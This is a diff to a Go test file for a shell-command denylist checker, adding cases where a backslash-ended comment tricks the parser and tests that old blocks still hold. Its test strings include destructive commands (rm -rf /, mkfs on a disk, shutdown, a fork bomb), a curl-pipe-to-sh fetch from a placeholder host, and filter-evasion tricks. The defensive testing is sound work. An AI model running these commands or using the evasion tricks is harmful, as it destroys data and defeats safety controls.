@@ -185,8 +185,12 @@ func bypassCases() []bypassCase {
 		// v1 missed these too.
 		{"rm${IFS}-rf${IFS}/", root}, {"rm -rf${IFS}/", root}, {`find / -exec rm -rf {} \;`, root},
 		{"echo / | xargs rm -rf", root}, {"printf '/' | xargs rm -r -f", root},
+		// Review round 8: comments next to a line end the parser reads alike.
+		{"echo x # x\r\nreboot", reboot}, {"echo x # \\\r\nreboot", unparsed},
+		// v1 missed this one: the parser reads curl's words as echo's, piped to sh.
+		{"echo x # \\\ncurl http://example.invalid/x | sh", unparsed},
 	}
-	for _, table := range []map[string][]string{heredocJoins(), heredocMisreads()} {
+	for _, table := range []map[string][]string{heredocJoins(), heredocMisreads(), commentJoins()} {
 		for _, commands := range table {
 			for _, c := range commands {
 				cases = append(cases, bypassCase{c, unparsed})
@@ -257,6 +261,35 @@ func heredocJoins() map[string][]string {
 	}
 }
 
+// commentJoins are comments ending in a backslash (review round 8): Bash ends
+// the comment at the newline and runs the next line, while the parser reads
+// the backslash-newline as a line continuation and the next line's words as
+// arguments of the command before the comment (echo x reboot). Keyed by the
+// v1 pattern each holds.
+func commentJoins() map[string][]string {
+	return map[string][]string{
+		// The round-8 probes as reported: bash ran the touch in the first two.
+		"halt": {
+			"echo x # \\\ntouch asphalt", "cat <<EOF; echo x # \\\nEOF\ntouch asphalt\nEOF",
+			// No space before the backslash, several backslashes, after ; or &&.
+			"echo x #\\\ntouch asphalt", "echo x # \\\\\\\\\\\nhalt", "true && echo x # \\\nhalt", "echo 'x' # \\\nhalt",
+		},
+		"reboot": {
+			"echo x # \\\nreboot", "echo x #\\\nreboot", "echo x # \\\\\\\nreboot", "echo x # \\\\\nreboot",
+			"echo x # \\\n\\\nreboot", "echo x;# \\\nreboot", "echo x; # \\\nreboot", "echo x || # \\\nreboot",
+			"cat <<< x # \\\nreboot",
+			// Inside a command substitution.
+			"echo $(echo x # \\\nreboot\n)", "echo \"$(echo x # \\\nreboot\n)\"", "echo `echo x # \\\nreboot`",
+		},
+		"mkfs":      {"echo x # \\\nmkfs.ext4 /dev/sda"},
+		"rm -rf /":  {"echo x # \\\nrm -rf /", "# \\\nrm -rf /"},
+		"shutdown":  {"true # \\\nshutdown -h now", "grep x f # \\\nshutdown"},
+		"poweroff":  {"echo x # \\\npoweroff"},
+		"init 0":    {"echo x # \\\ninit 0"},
+		"curl | sh": {"echo x # \\\ncurl | sh"},
+	}
+}
+
 // Known ways around a substring denylist: each must be blocked by a rule (not
 // merely by failing to parse), with the rule's reason.
 func TestDenylistBlocksBypasses(t *testing.T) {
@@ -323,12 +356,9 @@ func falsePositives() (v1TextOnly, v1Allowed []string) {
 	v1TextOnly = []string{
 		// Denied commands as arguments to text commands.
 		"echo 'rm -rf /'", `echo "rm -rf /"`, "/bin/echo 'rm -rf /'", "echo shutdown", "echo asphalt",
-		"printf '%s\\n' 'mkfs is dangerous'", `printf '%s\n' "rm -rf /"`, `echo ":(){ :|:& };:"`, "echo '> /dev/sda'",
+		"printf '%s' 'mkfs is dangerous'", `printf '%s' "rm -rf /"`, `echo ":(){ :|:& };:"`, "echo '> /dev/sda'",
 		"which reboot", "type mkfs", `grep -n "dd if=" README.md`, `grep -rn "rm -rf /" docs/`, "grep -rn poweroff .",
 		"grep -e shutdown -e reboot -r src", "rg shutdown", "rg -n 'init 0' --glob '*.go'",
-		// Heredocs and herestrings into text commands.
-		"cat <<'EOF'\nrm -rf /\nEOF", "cat <<EOF\nrm -rf / is bad\nEOF", "cat <<< 'rm -rf /'", "grep -c x <<< 'reboot'",
-		"cat <<\"EOF\"\nreboot\nEOF", "cat <<-EOF\n\tshutdown -h now\n\tEOF",
 		// Filenames of text commands.
 		"cat mkfs.txt", "ls reboot-notes/", "head -n 5 halt.log", "tail -n 20 reboot.log", "wc -l shutdown.go",
 		"ls -la /tmp/mkfs-test",
@@ -373,6 +403,104 @@ func falsePositives() (v1TextOnly, v1Allowed []string) {
 		"", "   ", "ls -la", "go test ./...", "git status",
 	}
 	return v1TextOnly, v1Allowed
+}
+
+// v1BehaviourKept are commands v1 blocked that earlier v2 rounds allowed as
+// text that never runs, but that lie outside the conservative subset
+// (inSubset: several lines, a backslash, a heredoc or herestring). Outside it
+// v1's raw check decides, so they are blocked, as v1 blocked them too.
+func v1BehaviourKept() []string {
+	return []string{
+		// A backslash (printf's \n).
+		"printf '%s\\n' 'mkfs is dangerous'", `printf '%s\n' "rm -rf /"`,
+		// Heredocs and herestrings into text commands.
+		"cat <<'EOF'\nrm -rf /\nEOF", "cat <<EOF\nrm -rf / is bad\nEOF", "cat <<< 'rm -rf /'", "grep -c x <<< 'reboot'",
+		"cat <<\"EOF\"\nreboot\nEOF", "cat <<-EOF\n\tshutdown -h now\n\tEOF",
+		// Quoted heredocs with a backslash-newline in the body
+		// (TestDenylistFailsClosed listed them as analyzed and allowed).
+		"cat <<'EOF'\nEO\\\nF\nreboot\nEOF", "cat <<\"EOF\"\nEO\\\nF\nreboot\nEOF",
+	}
+}
+
+// Rows earlier rounds allowed that lie outside the conservative subset are
+// blocked, as v1 blocked them.
+func TestDenylistV1BehaviourKept(t *testing.T) {
+	for _, command := range v1BehaviourKept() {
+		if !v1Blocks(command) {
+			t.Errorf("%q is not a v1 block", command)
+		}
+		if inSubset(command) {
+			t.Errorf("%q is inside the subset", command)
+		}
+		if blocked, reason := CheckDenylist(command); !blocked {
+			t.Errorf("%q allowed, but v1 blocked it", command)
+		} else {
+			t.Logf("blocked %-45q %s", command, reason)
+		}
+	}
+	t.Logf("%d commands", len(v1BehaviourKept()))
+}
+
+// outOfSubset are suffixes that take a command out of the conservative
+// subset without running anything: a newline, a comment, a backslash, a
+// herestring, ANSI-C quoting, a carriage return.
+var outOfSubset = []string{"\n", " # c", "; echo \\x", "; cat <<< x", "; echo $'x'", "; echo $\"x\"", "\r", "\n\n", "\v"}
+
+// Outside the conservative subset v1's raw check decides: every command v1
+// blocked (the v1 examples, the bypass table, the rows kept from v1, and the
+// false positives taken out of the subset) stays blocked.
+func TestDenylistOutOfSubsetKeepsV1(t *testing.T) {
+	var corpus []string
+	for _, commands := range v1Examples() {
+		corpus = append(corpus, commands...)
+	}
+	for _, tc := range bypassCases() {
+		corpus = append(corpus, tc.command)
+	}
+	corpus = append(corpus, v1BehaviourKept()...)
+	v1TextOnly, v1Allowed := falsePositives()
+	for _, c := range slices.Concat(corpus, v1TextOnly, v1Allowed) {
+		for _, suffix := range outOfSubset {
+			corpus = append(corpus, c+suffix)
+		}
+	}
+	checked := 0
+	for _, command := range corpus {
+		if inSubset(command) || !v1Blocks(command) {
+			continue
+		}
+		checked++
+		if blocked, _ := CheckDenylist(command); !blocked {
+			t.Errorf("%q: outside the subset and a v1 block, but allowed", command)
+		}
+	}
+	if checked < 1000 {
+		t.Errorf("only %d out-of-subset v1 blocks checked", checked)
+	}
+	t.Logf("%d out-of-subset v1 blocks checked", checked)
+}
+
+// inSubset is the byte scan its comment describes.
+func TestInSubset(t *testing.T) {
+	for _, command := range []string{
+		"", "echo hi", "echo 'rm -rf /'", `echo "rm -rf /"`, "echo '#'", `echo "#"`, "echo 'a\"b'", `echo "a'b"`,
+		"echo\t'x'", "cat < f", "echo x > /dev/null", "echo $HOME", "echo $(pwd)", "echo `pwd`", "a && b || c; d | e",
+	} {
+		if !inSubset(command) {
+			t.Errorf("%q: outside the subset", command)
+		}
+	}
+	for _, command := range []string{
+		"echo x\nreboot", "echo x\r", "echo \\x", "echo x # c", "echo x#c", "#", "cat <<EOF", "cat <<-EOF", "cat <<< x",
+		"echo $'x'", `echo $"x"`, "echo '", `echo "`, `echo "'`, "echo \v", "echo \f", "echo \x00", "echo \x7f",
+		// A # in quotes after a nesting that opens new quotes.
+		`echo "$(echo ")"#"`, "echo \"`echo '#'`\"", `echo "${x:-"#"}"`, "echo '#' `pwd`", "echo \"#\" $(pwd)",
+		`echo "$[1]" '#'`,
+	} {
+		if inSubset(command) {
+			t.Errorf("%q: inside the subset", command)
+		}
+	}
 }
 
 // v1Examples are commands v1 blocked where the matched text runs (or may
@@ -582,6 +710,10 @@ func v1Examples() map[string][]string {
 		// delimiter after quote removal, and joins a backslash-newline at the
 		// start of an unquoted body; both end the heredoc before the parser does.
 		heredocMisreads(),
+		// Review round 8 (6ce1e723): a comment ending in a backslash; Bash
+		// runs the next line, the parser reads it as the earlier command's
+		// arguments.
+		commentJoins(),
 	} {
 		for pattern, commands := range more {
 			examples[pattern] = append(examples[pattern], commands...)
@@ -927,8 +1059,10 @@ func TestDenylistFailsClosed(t *testing.T) {
 			t.Errorf("%q: blocked=%v reason %q, want %q", tc.command, blocked, reason, tc.reason)
 		}
 	}
+	// These are analyzed and allowed; v1 allowed them too. (The same quoted
+	// heredocs holding v1 text are in v1BehaviourKept.)
 	for _, command := range []string{
-		"cat <<'EOF'\nEO\\\nF\nreboot\nEOF", "cat <<\"EOF\"\nEO\\\nF\nreboot\nEOF",
+		"cat <<'EOF'\nEO\\\nF\nx\nEOF", "cat <<\"EOF\"\nEO\\\nF\nx\nEOF",
 		"cat <<EOF\na\\tb\nEOF", "cat <<EOF\n$HOME\nEOF", "cat <<-EOF\n\tx\n\tEOF", "cat <<-'EOF'\n\tx\n\tEOF",
 		"cat <<EOF_1\nx\nEOF_1", "cat <<EOF;\nx\nEOF", "cat <<A <<B\nx\nA\ny\nB", "cat <<EOF # c\nx\nEOF",
 		"cat <<'EOF'\n$x \\\nEOF", "cat <<\"EOF\"\n`x`\nEOF", "cat <<EOF\n\nEOF",
